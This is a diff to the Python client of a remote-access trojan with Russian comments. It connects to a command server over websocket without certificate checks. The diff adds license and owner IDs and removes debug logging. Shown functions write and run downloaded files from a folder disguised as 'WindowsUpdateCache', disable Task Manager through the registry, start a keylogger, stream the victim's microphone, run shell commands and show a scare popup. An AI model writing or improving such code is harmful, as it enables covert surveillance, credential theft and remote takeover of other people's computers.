@@ -1,5 +1,5 @@
 import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, tempfile
-import platform, getpass, shutil, re, random, io, queue
+import platform, getpass, shutil, re, random, io, queue, uuid
 from concurrent.futures import ThreadPoolExecutor
 
 print("[BOOT] Starting client...", flush=True)
@@ -66,7 +66,12 @@ if not cfg:
 
 SERVER_WS = cfg.get("server", "").strip().rstrip("/")
 CLIENT_TOKEN = cfg.get("token", "")
-CLIENT_ID = cfg.get("client_id", socket.gethostname().replace(" ", "_").lower())
+LICENSE_ID = cfg.get("license_id", "")
+OWNER = cfg.get("owner", "")
+
+# Генерируем УНИКАЛЬНЫЙ HWID для этого ПК
+HWID = str(uuid.uuid4())[:8]
+CLIENT_ID = f"{LICENSE_ID}_{HWID}"
 
 print(f"[BOOT] Server: {SERVER_WS}", flush=True)
 print(f"[BOOT] ID: {CLIENT_ID}", flush=True)
@@ -208,10 +213,7 @@ def set_system_mute(mute=True):
     return False
 
 def run_screamer():
-    if not HAVE_TK: 
-        print("[SCREAMER] tkinter not available", flush=True)
-        return
-    print(f"[SCREAMER] HAVE_PIL={HAVE_PIL}", flush=True)
+    if not HAVE_TK: return
     def _show():
         try:
             root = tk.Tk()
@@ -221,13 +223,11 @@ def run_screamer():
             if winsound:
                 try: winsound.Beep(2500, 800)
                 except: pass
-
             shown = False
             if HAVE_PIL:
                 try:
                     raw_b64 = SCREAMER_B64.split(",", 1)[1] if "," in SCREAMER_B64 else SCREAMER_B64
                     raw = base64.b64decode(raw_b64, validate=False)
-                    print(f"[SCREAMER] decoded {len(raw)} bytes", flush=True)
                     if len(raw) > 100:
                         img = Image.open(io.BytesIO(raw))
                         img.load()
@@ -238,19 +238,12 @@ def run_screamer():
                         lbl.image = photo
                         lbl.pack(expand=True)
                         shown = True
-                        print("[SCREAMER] image shown", flush=True)
-                    else:
-                        print("[SCREAMER] base64 too short — обрезан", flush=True)
-                except Exception as e:
-                    print(f"[SCREAMER] PIL error: {e}", flush=True)
-
+                except: pass
             if not shown:
                 tk.Label(root, text="БУ!", fg="white", bg="black", font=("Arial", 200, "bold")).pack(expand=True)
-
             root.after(3000, root.destroy)
             root.mainloop()
-        except Exception as e:
-            print(f"[SCREAMER] fatal: {e}", flush=True)
+        except: pass
     threading.Thread(target=_show, daemon=True).start()
 
 REAPER_ASCII = """
@@ -415,10 +408,8 @@ def toggle_taskmgr():
     if not winreg: return
     try:
         k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_READ | winreg.KEY_SET_VALUE)
-        try:
-            val, _ = winreg.QueryValueEx(k, "DisableTaskMgr")
-        except FileNotFoundError:
-            val = 0
+        try: val, _ = winreg.QueryValueEx(k, "DisableTaskMgr")
+        except FileNotFoundError: val = 0
         new_val = 0 if val == 1 else 1
         winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, new_val)
         winreg.CloseKey(k)
@@ -467,38 +458,32 @@ def kill_proc(pid):
 
 def run_file_b64(filename, b64data):
     try:
-        print(f"[FILE] got {filename}, b64 len={len(b64data)}", flush=True)
         b64data = "".join(b64data.split())
         raw = base64.b64decode(b64data, validate=True)
-        print(f"[FILE] decoded {len(raw)} bytes", flush=True)
         
         appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
         save_dir = os.path.join(appdata, "WindowsUpdateCache")
         os.makedirs(save_dir, exist_ok=True)
-        
         path = os.path.join(save_dir, filename)
+        
         with open(path, "wb") as f:
             f.write(raw)
             
-        if not os.path.exists(path) or os.path.getsize(path) == 0:
-            send_ws_json({"type": "log", "text": f"[FILE] файл не записался: {path}"})
-            return
-            
         ext = os.path.splitext(filename)[1].lower()
         
-        if ext == ".py":
+        if ext == ".exe":
+            result = ctypes.windll.shell32.ShellExecuteW(None, "open", path, None, None, 1)
+            if result <= 32:
+                subprocess.Popen(f'start "" "{path}"', shell=True)
+        elif ext == ".py":
             pythonw = sys.executable.replace("python.exe", "pythonw.exe")
-            if not os.path.exists(pythonw):
-                pythonw = sys.executable
+            if not os.path.exists(pythonw): pythonw = sys.executable
             subprocess.Popen([pythonw, path], close_fds=True)
-        elif ext == ".exe":
-            os.startfile(path)
         else:
             os.startfile(path)
             
         send_ws_json({"type": "log", "text": f"[FILE] запущен: {filename} ({len(raw)} байт)"})
     except Exception as e:
-        print(f"[FILE] error: {e}", flush=True)
         send_ws_json({"type": "log", "text": f"[FILE] ошибка: {e}"})
 
 def start_keylogger():
@@ -610,7 +595,6 @@ def stream_mic():
         send_ws_json({"type": "log", "text": "[MIC] sounddevice not installed"})
         return
     _mic_stop_event.clear()
-    print("[MIC] starting...", flush=True)
     mic_queue = queue.Queue(maxsize=8)
     chunk_count = [0]
 
@@ -619,7 +603,7 @@ def stream_mic():
         try:
             b, a = butter(2, 120.0 / (44100 / 2), btype='high')
         except Exception as e:
-            print(f"[MIC] butter error: {e}", flush=True)
+            pass
 
     def callback(indata, frames, time_info, status):
         if _mic_stop_event.is_set(): return
@@ -643,17 +627,14 @@ def stream_mic():
                 try: mic_queue.get_nowait()
                 except: pass
             mic_queue.put_nowait(pcm)
-        except Exception as e:
-            pass
+        except: pass
 
     def _mic_sender():
         while not _mic_stop_event.is_set():
             try:
                 chunk = mic_queue.get(timeout=0.5)
-                ok = send_ws_bin_direct(b"MIC:" + chunk)
+                send_ws_bin_direct(b"MIC:" + chunk)
                 chunk_count[0] += 1
-                if chunk_count[0] % 50 == 0:
-                    print(f"[MIC] sent {chunk_count[0]} chunks, last ok={ok}", flush=True)
             except queue.Empty: continue
             except: pass
 
@@ -661,10 +642,8 @@ def stream_mic():
     try:
         with sd.InputStream(channels=1, samplerate=44100, dtype="int16",
                             callback=callback, blocksize=1024, latency='low'):
-            print("[MIC] InputStream opened", flush=True)
             while not _mic_stop_event.is_set(): time.sleep(0.1)
     except Exception as e:
-        print(f"[MIC] error: {e}", flush=True)
         send_ws_json({"type": "log", "text": f"[MIC] Ошибка: {e}"})
 
 def _run_cmd_shell(cmd):
@@ -745,7 +724,7 @@ def handle_command(cmd):
 async def connect():
     global ws_conn, ws_loop
     ws_loop = asyncio.get_running_loop()
-    url = f"{SERVER_WS}/{CLIENT_ID}?token={CLIENT_TOKEN}"
+    url = f"{SERVER_WS}/{CLIENT_ID}?token={CLIENT_TOKEN}&owner={OWNER}"
     ssl_ctx = ssl._create_unverified_context() if url.startswith("wss") else None
     
     while True:
@@ -771,6 +750,5 @@ async def connect():
         await asyncio.sleep(3)
 
 if __name__ == "__main__":
-    print("[BOOT] Starting websocket thread...", flush=True)
     threading.Thread(target=lambda: asyncio.run(connect()), daemon=True).start()
     while True: time.sleep(3600)
